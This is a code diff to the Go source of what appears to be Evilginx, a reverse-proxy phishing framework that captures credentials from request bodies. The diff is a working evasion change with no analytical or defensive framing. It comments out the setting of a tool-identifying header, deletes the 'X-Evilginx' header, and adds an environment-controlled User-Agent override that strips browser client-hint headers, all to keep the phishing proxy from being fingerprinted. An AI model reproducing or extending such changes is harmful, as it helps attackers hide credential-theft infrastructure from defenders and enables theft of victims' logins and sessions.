@@ -466,7 +466,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 						return p.blockRequest(req)
 					}
 				}
-				req.Header.Set(p.getHomeDir(), o_host)
+				// req.Header.Set(p.getHomeDir(), o_host)
 
 				if ps.SessionId != "" {
 					if s, ok := p.sessions[ps.SessionId]; ok {
@@ -560,7 +560,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 								log.Warning("lure: redirector path escapes redirectors dir, refusing: %s", req_path)
 								return p.blockRequest(req)
 							}
-	
+
 							if _, err := os.Stat(path); !os.IsNotExist(err) {
 								fdata, err := ioutil.ReadFile(path)
 								if err == nil {
@@ -666,7 +666,7 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 
 				// check for creds in request body
 				if pl != nil && ps.SessionId != "" {
-					req.Header.Set(p.getHomeDir(), o_host)
+					// req.Header.Set(p.getHomeDir(), o_host)
 					body, err := ioutil.ReadAll(req.Body)
 					if err == nil {
 						req.Body = ioutil.NopCloser(bytes.NewBuffer([]byte(body)))
@@ -886,6 +886,17 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 				}
 			}
 
+			// --- EVILGINX_UA override + client hint strip + X-Evilginx removal ---
+			if ua := os.Getenv("EVILGINX_UA"); ua != "" {
+				req.Header.Set("User-Agent", ua)
+				for k := range req.Header {
+					lk := strings.ToLower(k)
+					if strings.HasPrefix(lk, "sec-ch-") {
+						req.Header.Del(k)
+					}
+				}
+			}
+			req.Header.Del("X-Evilginx")
 			return req, nil
 		})
 
